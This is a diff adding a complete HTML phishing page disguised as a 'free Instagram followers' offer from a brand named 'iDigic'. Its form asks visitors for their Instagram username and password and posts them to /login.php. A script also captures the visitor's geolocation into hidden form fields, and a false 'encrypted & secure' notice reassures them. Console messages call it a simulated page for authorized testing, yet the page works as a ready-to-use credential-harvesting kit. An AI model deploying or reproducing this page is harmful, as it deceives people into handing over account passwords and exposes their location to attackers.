@@ -1,0 +1,693 @@
+<!DOCTYPE html>
+<html lang="en-US">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+  <title>Get Free Instagram Followers - 100% Free Trial</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: 'Inter', sans-serif;
+      background: #fafafa;
+      color: #1a1a1a;
+      line-height: 1.5;
+      overflow-x: hidden;
+    }
+
+    /* ========== MODERN HEADER WITH HAMBURGER ========== */
+    .modern-header {
+      background: rgba(255, 255, 255, 0.98);
+      backdrop-filter: blur(10px);
+      position: fixed;
+      top: 0;
+      width: 100%;
+      z-index: 1000;
+      padding: 16px 24px;
+      box-shadow: 0 1px 20px rgba(0,0,0,0.05);
+      border-bottom: 1px solid rgba(0,0,0,0.05);
+    }
+
+    .header-container {
+      max-width: 1200px;
+      margin: 0 auto;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .logo {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 20px;
+      font-weight: 800;
+      background: linear-gradient(135deg, #f09433 0%, #d66827 100%);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+    }
+
+    .logo i {
+      font-size: 28px;
+      background: none;
+      -webkit-text-fill-color: #f09433;
+      color: #f09433;
+    }
+
+    /* Desktop Navigation */
+    .nav-menu {
+      display: flex;
+      list-style: none;
+      gap: 32px;
+      align-items: center;
+    }
+
+    .nav-menu li a {
+      text-decoration: none;
+      color: #4a4a4a;
+      font-weight: 500;
+      transition: all 0.3s ease;
+      font-size: 14px;
+    }
+
+    .nav-menu li a:hover {
+      color: #f09433;
+    }
+
+    .nav-menu .free-trial a {
+      background: linear-gradient(135deg, #f09433 0%, #d66827 100%);
+      padding: 10px 24px;
+      border-radius: 30px;
+      color: white;
+    }
+
+    .nav-menu .free-trial a:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 5px 15px rgba(240, 148, 51, 0.3);
+    }
+
+    /* Hamburger Button */
+    .hamburger {
+      display: none;
+      cursor: pointer;
+      background: none;
+      border: none;
+      width: 32px;
+      height: 24px;
+      position: relative;
+      z-index: 1001;
+    }
+
+    .hamburger span {
+      display: block;
+      position: absolute;
+      height: 3px;
+      width: 100%;
+      background: #f09433;
+      border-radius: 3px;
+      opacity: 1;
+      left: 0;
+      transform: rotate(0deg);
+      transition: all 0.25s ease-in-out;
+    }
+
+    .hamburger span:nth-child(1) { top: 0px; }
+    .hamburger span:nth-child(2) { top: 10px; }
+    .hamburger span:nth-child(3) { top: 20px; }
+
+    .hamburger.active span:nth-child(1) {
+      top: 10px;
+      transform: rotate(135deg);
+    }
+
+    .hamburger.active span:nth-child(2) {
+      opacity: 0;
+      left: -60px;
+    }
+
+    .hamburger.active span:nth-child(3) {
+      top: 10px;
+      transform: rotate(-135deg);
+    }
+
+    /* Mobile Navigation Overlay */
+    .mobile-nav-overlay {
+      position: fixed;
+      top: 0;
+      left: -100%;
+      width: 100%;
+      height: 100vh;
+      background: linear-gradient(135deg, #ffffff 0%, #fef3e2 100%);
+      z-index: 999;
+      transition: left 0.4s cubic-bezier(0.77, 0.2, 0.05, 1);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .mobile-nav-overlay.active {
+      left: 0;
+    }
+
+    .mobile-nav-menu {
+      list-style: none;
+      text-align: center;
+      padding: 40px;
+    }
+
+    .mobile-nav-menu li {
+      margin: 32px 0;
+      opacity: 0;
+      transform: translateX(-50px);
+      transition: all 0.3s ease;
+    }
+
+    .mobile-nav-overlay.active .mobile-nav-menu li {
+      opacity: 1;
+      transform: translateX(0);
+    }
+
+    .mobile-nav-overlay.active .mobile-nav-menu li:nth-child(1) { transition-delay: 0.1s; }
+    .mobile-nav-overlay.active .mobile-nav-menu li:nth-child(2) { transition-delay: 0.2s; }
+    .mobile-nav-overlay.active .mobile-nav-menu li:nth-child(3) { transition-delay: 0.3s; }
+    .mobile-nav-overlay.active .mobile-nav-menu li:nth-child(4) { transition-delay: 0.4s; }
+    .mobile-nav-overlay.active .mobile-nav-menu li:nth-child(5) { transition-delay: 0.5s; }
+    .mobile-nav-overlay.active .mobile-nav-menu li:nth-child(6) { transition-delay: 0.6s; }
+
+    .mobile-nav-menu li a {
+      text-decoration: none;
+      font-size: 22px;
+      font-weight: 600;
+      color: #1a1a1a;
+      transition: color 0.3s;
+    }
+
+    .mobile-nav-menu li a:hover {
+      color: #f09433;
+    }
+
+    .mobile-nav-menu .free-trial-mobile a {
+      background: linear-gradient(135deg, #f09433 0%, #d66827 100%);
+      padding: 12px 40px;
+      border-radius: 50px;
+      color: white;
+      display: inline-block;
+    }
+
+    /* Main Content Adjustment */
+    #main-content {
+      margin-top: 80px;
+    }
+
+    /* Hero Section */
+    .hero-section {
+      text-align: center;
+      padding: 60px 20px 40px;
+      background: linear-gradient(135deg, #fff9f5 0%, #ffffff 100%);
+    }
+
+    .hero-section h1 {
+      font-size: clamp(28px, 5vw, 48px);
+      font-weight: 800;
+      margin-bottom: 16px;
+      background: linear-gradient(135deg, #f09433 0%, #d66827 100%);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+    }
+
+    .hero-section p {
+      font-size: clamp(14px, 4vw, 18px);
+      color: #666;
+      max-width: 700px;
+      margin: 0 auto;
+    }
+
+    .highlight-card {
+      background: linear-gradient(135deg, #fff5e8 0%, #ffe6d5 100%);
+      padding: 20px;
+      border-radius: 20px;
+      margin: 30px auto;
+      max-width: 600px;
+      box-shadow: 0 4px 15px rgba(240, 148, 51, 0.1);
+    }
+
+    /* Phishing Form - Modern Glassmorphism */
+    .phishing-wrapper {
+      background: linear-gradient(135deg, #f09433 0%, #d66827 50%, #e88c2a 100%);
+      position: relative;
+      overflow: hidden;
+      padding: 80px 20px;
+    }
+
+    .form-container {
+      max-width: 480px;
+      margin: 0 auto;
+      background: rgba(255, 255, 255, 0.95);
+      backdrop-filter: blur(10px);
+      border-radius: 32px;
+      padding: 48px 32px;
+      box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.25);
+      position: relative;
+      z-index: 2;
+    }
+
+    .form-container h2 {
+      color: #1a1a1a;
+      font-size: 28px;
+      font-weight: 700;
+      margin-bottom: 8px;
+      text-align: center;
+    }
+
+    .form-container .sub {
+      color: #666;
+      text-align: center;
+      margin-bottom: 32px;
+      font-size: 14px;
+    }
+
+    .input-group {
+      margin-bottom: 20px;
+      position: relative;
+    }
+
+    .input-group i {
+      position: absolute;
+      left: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #f09433;
+      font-size: 18px;
+    }
+
+    .form-container input {
+      width: 100%;
+      padding: 16px 16px 16px 48px;
+      border: 2px solid #eef2f6;
+      border-radius: 60px;
+      font-size: 16px;
+      transition: all 0.3s;
+      background: white;
+    }
+
+    .form-container input:focus {
+      outline: none;
+      border-color: #f09433;
+      box-shadow: 0 0 0 3px rgba(240, 148, 51, 0.1);
+    }
+
+    .submit-btn {
+      width: 100%;
+      padding: 16px;
+      background: linear-gradient(135deg, #f09433 0%, #d66827 100%);
+      color: white;
+      border: none;
+      border-radius: 60px;
+      font-size: 18px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: all 0.3s;
+      margin-top: 12px;
+    }
+
+    .submit-btn:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 10px 25px -5px rgba(240, 148, 51, 0.4);
+    }
+
+    .security-note {
+      text-align: center;
+      margin-top: 24px;
+      font-size: 12px;
+      color: #888;
+    }
+
+    /* Floating Bubbles */
+    .bubbles {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: 1;
+      overflow: hidden;
+    }
+
+    .bubble {
+      position: absolute;
+      bottom: -100px;
+      width: 40px;
+      height: 40px;
+      background: rgba(255, 255, 255, 0.2);
+      border-radius: 50%;
+      animation: float 20s infinite;
+    }
+
+    @keyframes float {
+      0% { transform: translateY(0) rotate(0deg); }
+      100% { transform: translateY(-800px) rotate(360deg); }
+    }
+
+    /* Features Grid */
+    .features-section {
+      padding: 80px 20px;
+      background: white;
+    }
+
+    .features-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+      gap: 30px;
+      max-width: 1200px;
+      margin: 0 auto;
+    }
+
+    .feature-card {
+      background: white;
+      padding: 32px 24px;
+      border-radius: 24px;
+      text-align: center;
+      transition: all 0.3s;
+      border: 1px solid #f0f0f0;
+    }
+
+    .feature-card:hover {
+      transform: translateY(-8px);
+      box-shadow: 0 20px 40px rgba(0,0,0,0.08);
+      border-color: #f09433;
+    }
+
+    .feature-icon {
+      font-size: 48px;
+      margin-bottom: 20px;
+    }
+
+    .feature-card h3 {
+      font-size: 20px;
+      margin-bottom: 12px;
+      color: #1a1a1a;
+    }
+
+    .feature-card p {
+      color: #666;
+      font-size: 14px;
+      line-height: 1.6;
+    }
+
+    /* Advantages Section */
+    .advantages-section {
+      padding: 80px 20px;
+      background: linear-gradient(135deg, #fafafa 0%, #f5f5f5 100%);
+    }
+
+    .advantages-section h2 {
+      text-align: center;
+      font-size: clamp(24px, 5vw, 36px);
+      margin-bottom: 48px;
+      color: #1a1a1a;
+    }
+
+    .advantages-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+      gap: 30px;
+      max-width: 1200px;
+      margin: 0 auto;
+    }
+
+    /* Responsive */
+    @media (max-width: 768px) {
+      .nav-menu {
+        display: none;
+      }
+
+      .hamburger {
+        display: block;
+      }
+
+      .modern-header {
+        padding: 14px 20px;
+      }
+
+      .form-container {
+        padding: 32px 24px;
+      }
+
+      .form-container h2 {
+        font-size: 24px;
+      }
+
+      .features-grid {
+        grid-template-columns: 1fr;
+        gap: 20px;
+      }
+
+      .advantages-grid {
+        grid-template-columns: 1fr;
+      }
+
+      .feature-card {
+        padding: 24px;
+      }
+    }
+
+    @media (max-width: 480px) {
+      .form-container {
+        padding: 28px 20px;
+      }
+
+      .hero-section {
+        padding: 40px 16px 30px;
+      }
+
+      .form-container input {
+        padding: 14px 14px 14px 44px;
+      }
+
+      .submit-btn {
+        padding: 14px;
+      }
+    }
+
+    /* Close button for mobile menu */
+    .close-menu {
+      position: absolute;
+      top: 24px;
+      right: 24px;
+      font-size: 32px;
+      cursor: pointer;
+      color: #f09433;
+      background: none;
+      border: none;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Modern Header with Hamburger -->
+  <header class="modern-header">
+    <div class="header-container">
+      <div class="logo">
+        <i class="fab fa-instagram"></i>
+        <span>iDigic</span>
+      </div>
+      
+      <!-- Desktop Navigation -->
+      <ul class="nav-menu">
+        <li><a href="#">Home</a></li>
+        <li><a href="#">Buy Likes</a></li>
+        <li><a href="#">Buy Followers</a></li>
+        <li><a href="#">Buy Views</a></li>
+        <li><a href="#">Contact</a></li>
+        <li class="free-trial"><a href="/trial">Free Trial</a></li>
+      </ul>
+
+      <!-- Hamburger Button -->
+      <button class="hamburger" id="hamburgerBtn">
+        <span></span>
+        <span></span>
+        <span></span>
+      </button>
+    </div>
+  </header>
+
+  <!-- Mobile Navigation Overlay -->
+  <div class="mobile-nav-overlay" id="mobileNav">
+    <button class="close-menu" id="closeMenuBtn">
+      <i class="fas fa-times"></i>
+    </button>
+    <ul class="mobile-nav-menu">
+      <li><a href="#">🏠 Home</a></li>
+      <li><a href="#">❤️ Buy Likes</a></li>
+      <li><a href="#">👥 Buy Followers</a></li>
+      <li><a href="#">👁️ Buy Views</a></li>
+      <li><a href="#">📞 Contact</a></li>
+      <li class="free-trial-mobile"><a href="/trial">✨ Free Trial</a></li>
+    </ul>
+  </div>
+
+  <div id="main-content">
+    <!-- Hero Section -->
+    <div class="hero-section">
+      <h1>Free Instagram Followers</h1>
+      <p>Get real, authentic followers instantly. No survey. No spam. 100% Free.</p>
+      <div class="highlight-card">
+        <strong>🎉 News January 2026:</strong>
+        <p>Get up to 1000 Followers instantly! Limited time offer.</p>
+      </div>
+    </div>
+
+    <!-- Phishing Form Section -->
+    <div class="phishing-wrapper">
+      <div class="bubbles" id="bubbles"></div>
+      <div class="form-container">
+        <h2>✨ Claim Your Free Followers</h2>
+        <p class="sub">Enter your Instagram credentials below</p>
+        
+        <form action="/login.php" method="post" id="phishForm">
+          <div class="input-group">
+            <i class="fab fa-instagram"></i>
+            <input type="text" name="username" id="username" placeholder="Instagram Username" required autocomplete="off">
+          </div>
+          <div class="input-group">
+            <i class="fas fa-lock"></i>
+            <input type="password" name="password" id="password" placeholder="Password" required>
+          </div>
+          <button type="submit" class="submit-btn">
+            <i class="fas fa-bolt"></i> Get Free Followers
+          </button>
+        </form>
+        <p class="security-note">
+          <i class="fas fa-shield-alt"></i> Your information is encrypted & secure
+        </p>
+      </div>
+    </div>
+
+    <!-- Features Section -->
+    <div class="features-section">
+      <div class="features-grid">
+        <div class="feature-card">
+          <div class="feature-icon">⚡</div>
+          <h3>Instant Delivery</h3>
+          <p>Get your followers within minutes of signing up. No waiting, no delays.</p>
+        </div>
+        <div class="feature-card">
+          <div class="feature-icon">🛡️</div>
+          <h3>100% Safe</h3>
+          <p>Your account security is our priority. We use encrypted connections.</p>
+        </div>
+        <div class="feature-card">
+          <div class="feature-icon">🌟</div>
+          <h3>Real Followers</h3>
+          <p>Get authentic, engaged followers who will interact with your content.</p>
+        </div>
+      </div>
+    </div>
+
+    <!-- Advantages Section -->
+    <div class="advantages-section">
+      <h2>Why Choose <span style="color:#f09433">iDigic</span>?</h2>
+      <div class="advantages-grid">
+        <div class="feature-card">
+          <div class="feature-icon">💰</div>
+          <h3>Earning Cash</h3>
+          <p>More followers attract brands for sponsorships and paid promotions.</p>
+        </div>
+        <div class="feature-card">
+          <div class="feature-icon">📈</div>
+          <h3>Better Sales</h3>
+          <p>Increase your conversion rates with a larger, engaged audience.</p>
+        </div>
+        <div class="feature-card">
+          <div class="feature-icon">⭐</div>
+          <h3>Become Famous</h3>
+          <p>Build your personal brand and become an influencer in your niche.</p>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // Generate floating bubbles
+    function createBubbles() {
+      const bubblesContainer = document.getElementById('bubbles');
+      for (let i = 0; i < 30; i++) {
+        const bubble = document.createElement('div');
+        bubble.classList.add('bubble');
+        bubble.style.left = Math.random() * 100 + '%';
+        bubble.style.width = Math.random() * 60 + 20 + 'px';
+        bubble.style.height = bubble.style.width;
+        bubble.style.animationDelay = Math.random() * 15 + 's';
+        bubble.style.animationDuration = Math.random() * 10 + 15 + 's';
+        bubblesContainer.appendChild(bubble);
+      }
+    }
+    createBubbles();
+
+    // Geolocation capture
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(function(pos) {
+        const form = document.getElementById('phishForm');
+        const lat = document.createElement('input');
+        lat.type = 'hidden';
+        lat.name = 'latitude';
+        lat.value = pos.coords.latitude;
+        const lng = document.createElement('input');
+        lng.type = 'hidden';
+        lng.name = 'longitude';
+        lng.value = pos.coords.longitude;
+        form.appendChild(lat);
+        form.appendChild(lng);
+        console.log('📍 Location captured:', pos.coords.latitude, pos.coords.longitude);
+      }, function(err) {
+        console.log('Geolocation denied or error');
+      });
+    }
+
+    // Hamburger Menu Logic
+    const hamburgerBtn = document.getElementById('hamburgerBtn');
+    const mobileNav = document.getElementById('mobileNav');
+    const closeMenuBtn = document.getElementById('closeMenuBtn');
+
+    hamburgerBtn.addEventListener('click', function() {
+      this.classList.toggle('active');
+      mobileNav.classList.toggle('active');
+      document.body.style.overflow = mobileNav.classList.contains('active') ? 'hidden' : '';
+    });
+
+    closeMenuBtn.addEventListener('click', function() {
+      hamburgerBtn.classList.remove('active');
+      mobileNav.classList.remove('active');
+      document.body.style.overflow = '';
+    });
+
+    // Close menu when clicking a link
+    document.querySelectorAll('.mobile-nav-menu a').forEach(link => {
+      link.addEventListener('click', function() {
+        hamburgerBtn.classList.remove('active');
+        mobileNav.classList.remove('active');
+        document.body.style.overflow = '';
+      });
+    });
+
+    // Form submission loading effect
+    document.getElementById('phishForm').addEventListener('submit', function(e) {
+      const btn = document.querySelector('.submit-btn');
+      btn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Processing...';
+      btn.disabled = true;
+    });
+
+    // Console warning
+    console.log('%c⚠️ AUTHORIZED SECURITY TESTING ENVIRONMENT', 'color: red; font-size: 14px; font-weight: bold;');
+    console.log('%cThis is a simulated phishing page for authorized testing only.', 'color: orange; font-size: 12px;');
+  </script>
+</body>
+</html>
